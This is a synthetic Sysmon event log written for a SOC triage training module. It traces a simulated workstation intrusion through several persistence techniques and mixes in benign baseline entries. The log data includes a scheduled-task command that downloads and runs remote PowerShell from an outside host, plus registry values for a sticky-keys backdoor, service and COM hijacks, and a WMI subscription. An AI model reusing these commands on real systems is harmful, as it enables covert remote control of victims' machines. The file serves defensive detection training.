@@ -1,0 +1,111 @@
+# SYNTHETIC Sysmon (Operational) sample — generated for SOC-200 Module 06. NOT a real capture.
+# Format resembles Sysmon v15.15 rendered messages. Host: WS01 (10.10.10.21), user CORP\jsmith.
+# All times UTC. Scenario date 2026-12-16. Fields trimmed to what matters for triage.
+# EID = Sysmon Event ID. This data continues the WS01 intrusion from Modules 01/04/05:
+# an Office->PowerShell foothold that reached High integrity now plants persistence.
+# Benign baseline entries are mixed in on purpose — your job is to tell them apart.
+
+# ============================================================================
+# CONTEXT: the foothold process (from the Module-04 client-side chain) and the
+# Module-05 privilege escalation that elevated it. Use these as the ROOT when
+# you walk a write back up the tree.
+# ============================================================================
+
+EID=1  UTC=2026-12-16T10:02:11Z  ProcessCreate
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=6700
+  ProcessGuid={a1-6700}
+  ParentImage=C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE  ParentPID=4120
+  CommandLine="powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA..."
+  User=CORP\jsmith  IntegrityLevel=Medium
+
+EID=1  UTC=2026-12-16T10:03:48Z  ProcessCreate
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=7044
+  ProcessGuid={a1-7044}
+  ParentImage=C:\Windows\System32\fodhelper.exe  ParentPID=6990
+  CommandLine="powershell.exe -nop -w hidden -c IEX(...)"
+  User=CORP\jsmith  IntegrityLevel=High          # <-- elevated via Module-05 UAC bypass
+
+# ============================================================================
+# PERSISTENCE PLANTING BURST (all descend from PID 7044, the High-integrity shell)
+# ============================================================================
+
+# -- (A) HKCU Run key written by the foothold shell --
+EID=13 UTC=2026-12-16T10:04:02Z  RegistryValueSet
+  EventType=SetValue
+  TargetObject=HKU\S-1-5-21-1532298917-3312911208-2234762894-1114\Software\Microsoft\Windows\CurrentVersion\Run\OneDriveSync
+  Details="powershell.exe -nop -w hidden -enc SQBFAFgAIAB..."
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=7044  ProcessGuid={a1-7044}
+
+# -- (B) Startup-folder shortcut dropped by the foothold shell --
+EID=11 UTC=2026-12-16T10:04:40Z  FileCreate
+  TargetFilename=C:\Users\jsmith\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\Teams.lnk
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=7044  ProcessGuid={a1-7044}
+
+# -- (C) Scheduled task created: note the schtasks child of the shell --
+EID=1  UTC=2026-12-16T10:05:13Z  ProcessCreate
+  Image=C:\Windows\System32\schtasks.exe  PID=7210  ProcessGuid={a1-7210}
+  ParentImage=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  ParentPID=7044
+  CommandLine="schtasks /create /tn \MicrosoftEdgeUpdateTaskMachineCore /tr ""powershell -nop -w hidden -c IEX(New-Object Net.WebClient).DownloadString('http://203.0.113.37/u')"" /sc minute /mo 15 /ru SYSTEM /f"
+  User=CORP\jsmith  IntegrityLevel=High
+
+# -- (D) IFEO Debugger on sethc.exe (sticky-keys backdoor) --
+EID=12 UTC=2026-12-16T10:06:00Z  RegistryEvent  EventType=CreateKey
+  TargetObject=HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe
+  Image=C:\Windows\System32\reg.exe  PID=7260  ProcessGuid={a1-7260}
+EID=13 UTC=2026-12-16T10:06:01Z  RegistryValueSet
+  EventType=SetValue
+  TargetObject=HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\sethc.exe\Debugger
+  Details="C:\Windows\System32\cmd.exe"
+  Image=C:\Windows\System32\reg.exe  PID=7260  ProcessGuid={a1-7260}
+
+# -- (E) Existing service HIJACKED: ImagePath rewritten to a Temp binary --
+EID=13 UTC=2026-12-16T10:07:22Z  RegistryValueSet
+  EventType=SetValue
+  TargetObject=HKLM\System\CurrentControlSet\Services\Spooler\ImagePath
+  Details="C:\Windows\Temp\spoolsvc.exe"
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=7044  ProcessGuid={a1-7044}
+
+# -- (F) WMI permanent subscription: filter + consumer + binding --
+EID=19 UTC=2026-12-16T10:08:05Z  WmiEventFilter activity detected
+  Operation=Created  User=CORP\jsmith
+  Name="SysPerfFilter"
+  Query="SELECT * FROM __InstanceModificationEvent WITHIN 60 WHERE TargetInstance ISA 'Win32_PerfFormattedData_PerfOS_System' AND TargetInstance.SystemUpTime >= 200 AND TargetInstance.SystemUpTime < 320"
+EID=20 UTC=2026-12-16T10:08:06Z  WmiEventConsumer activity detected
+  Operation=Created  User=CORP\jsmith
+  Name="SysPerfConsumer"  Type=Command Line
+  Destination="powershell.exe -nop -w hidden -enc SQBFAFgAIAB..."
+EID=21 UTC=2026-12-16T10:08:07Z  WmiEventConsumerToFilter activity detected
+  Operation=Created  User=CORP\jsmith
+  Consumer="__EventFilter.Name=\"SysPerfConsumer\""  Filter="__EventFilter.Name=\"SysPerfFilter\""
+
+# -- (G) COM hijack in HKCU: InprocServer32 override pointing at a user-writable DLL --
+EID=13 UTC=2026-12-16T10:09:15Z  RegistryValueSet
+  EventType=SetValue
+  TargetObject=HKU\S-1-5-21-..-1114\Software\Classes\CLSID\{0358B920-0AC7-461F-98F4-58E32CD89148}\InprocServer32\(Default)
+  Details="C:\Users\jsmith\AppData\Local\mscoree.dll"
+  Image=C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe  PID=7044  ProcessGuid={a1-7044}
+
+# ============================================================================
+# BENIGN BASELINE (same stores, legitimate writers) — DO NOT alert on these
+# ============================================================================
+
+# Legit: a signed vendor installer adds a Run value for its updater.
+EID=13 UTC=2026-12-16T08:12:03Z  RegistryValueSet
+  EventType=SetValue
+  TargetObject=HKLM\Software\Microsoft\Windows\CurrentVersion\Run\AdobeAcrobatUpdate
+  Details="C:\Program Files\Common Files\Adobe\ARM\1.0\AdobeARM.exe"
+  Image=C:\Windows\System32\msiexec.exe  PID=3012  ProcessGuid={b2-3012}
+
+# Legit: GoogleUpdate (Chrome is installed on this box) scheduled task — signed task action.
+EID=1  UTC=2026-12-16T08:30:55Z  ProcessCreate
+  Image=C:\Windows\System32\schtasks.exe  PID=3140
+  ParentImage=C:\Program Files (x86)\Google\Update\GoogleUpdate.exe  ParentPID=3100
+  CommandLine="schtasks /create /tn GoogleUpdateTaskMachineUA /tr ""C:\Program Files (x86)\Google\Update\GoogleUpdate.exe /ua"" /sc hourly /f"
+  User=CORP\jsmith  IntegrityLevel=Medium
+
+# Legit: Windows Defender platform service install via signed installer.
+EID=13 UTC=2026-12-16T08:45:10Z  RegistryValueSet
+  EventType=SetValue
+  TargetObject=HKLM\System\CurrentControlSet\Services\WinDefend\ImagePath
+  Details="C:\ProgramData\Microsoft\Windows Defender\Platform\4.18.24090.11-0\MsMpEng.exe"
+  Image=C:\Windows\System32\services.exe  PID=688  ProcessGuid={b2-0688}
